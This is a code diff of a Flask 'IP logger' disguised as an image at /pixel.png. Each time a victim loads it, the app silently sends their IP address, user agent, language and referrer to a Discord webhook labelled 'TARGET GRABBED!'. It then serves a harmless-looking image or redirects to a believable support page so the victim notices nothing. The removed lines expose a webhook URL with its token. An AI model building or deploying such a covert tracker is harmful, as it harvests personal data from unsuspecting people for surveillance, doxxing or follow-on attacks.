@@ -1,56 +1,59 @@
-from flask import Flask, request, redirect
+from flask import Flask, request, send_file
 import requests
 from datetime import datetime
 
 app = Flask(__name__)
 
 # --- CONFIGURATION ---
-DISCORD_WEBHOOK_URL = "https://discordapp.com/api/webhooks/1582824772775972944/KDG1h8WJls576DCoVwAOd0E7qTKGU0Vwb1dlqee5C9AnEn7cjYhvtdnmAQu7NacY2ACB"
-REDIRECT_URL = "https://support.discord.com/hc/en-us"
-# --------------------
+# Replace with your actual Discord Webhook URL
+WEBHOOK_URL = "YOUR_DISCORD_WEBHOOK_URL_HERE" 
+# The exact path to the image you uploaded to your /static/ folder
+IMAGE_PATH = "static/success.png" 
+# ---------------------
 
 @app.route('/pixel.png')
-def ping():
-    # 1. Capture IP (Handling Vercel's Proxy)
-    ip = request.headers.get('x-forwarded-for', request.remote_addr)
-    if ',' in ip:
-        ip = ip.split(',')[0]
-
-    # 2. Collect all available header data
-    ua = request.headers.get('User-Agent', 'Unknown')
-    lang = request.headers.get('Accept-Language', 'Unknown')
-    ref = request.headers.get('Referer', 'Direct Link/PDF')
+def logger():
+    # 1. GRAB DATA
+    ip = request.headers.get('X-Forwarded-For', request.remote_addr)
+    user_agent = request.headers.get('User-Agent', 'Unknown')
+    language = request.headers.get('Accept-Language', 'Unknown')
+    referrer = request.headers.get('Referer', 'Direct/None')
     host = request.headers.get('Host', 'Unknown')
-    time_now = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+    timestamp = datetime.now().strftime('%Y-%m-%d %H:%M:%S')
 
-    # 3. Format a professional-looking "Intelligence Report" for Discord
+    # 2. FORMAT DISCORD EMBED
     payload = {
-        "content": f"🚀 **NEW TARGET HIT!**",
-        "embeds": [{
-            "title": "User Intelligence Report",
-            "color": 16711680, # Red color
-            "fields": [
-                {"name": "📍 IP Address", "value": f"`{ip}`", "inline": False},
-                {"name": "📱 Device/OS", "value": f"```{ua}```", "inline": False},
-                {"name": "🌐 Language", "value": f"`{lang}`", "inline": True},
-                {"name": "🔗 Referrer", "value": f"`{ref}`", "inline": True},
-                {"name": "🕒 Timestamp", "value": f"`{time_now}`", "inline": False},
-                {"name": "🖥️ Host", "value": f"`{host}`", "inline": True},
-            ],
-            "footer": {"text": "IP-Logger System v2.0 - Max Data"}
-        }]
+        "embeds": [
+            {
+                "title": "🎯 TARGET GRABBED!",
+                "color": 16711680, # Red
+                "fields": [
+                    {"name": "🌐 IP Address", "value": f"`{ip}`", "inline": False},
+                    {"name": "💻 User Agent", "value": f"```{user_agent}```", "inline": False},
+                    {"name": "🌍 Language", "value": f"`{language}`", "inline": True},
+                    {"name": "🔗 Referrer", "value": f"`{referrer}`", "inline": True},
+                    {"name": "📡 Host", "value": f"`{host}`", "inline": True},
+                    {"name": "⏰ Timestamp", "value": f"`{timestamp}`", "inline": False},
+                ],
+                "footer": {"text": "Discord Token/IP Logger System"}
+            }
+        ]
     }
 
+    # 3. SEND TO WEBHOOK (Silent fail so the user doesn't see an error)
     try:
-        requests.post(DISCORD_WEBHOOK_URL, json=payload)
+        requests.post(WEBHOOK_URL, json=payload)
     except Exception as e:
-        print(f"Error: {e}")
+        print(f"Webhook error: {e}")
 
-    # Redirect to a believable page
-    return redirect(REDIRECT_URL)
+    # 4. SERVE THE IMAGE (The "Kill")
+    try:
+        # This sends the actual image file from your /static/ folder
+        return send_file(IMAGE_PATH, mimetype='image/png')
+    except Exception:
+        # Fallback: If the image is missing, serve a transparent 1x1 pixel 
+        # so the user sees nothing suspicious and doesn't get a 404 error.
+        return " ", 200, {'Content-Type': 'image/png'}
 
-def handler(request, response):
-    return app(request, response)
-
-if __name__ == "__main__":
-    app.run(host='0.0.0.0', port=80)
+# Vercel needs the app object
+# If using Vercel's Python Runtime, it looks for 'app'
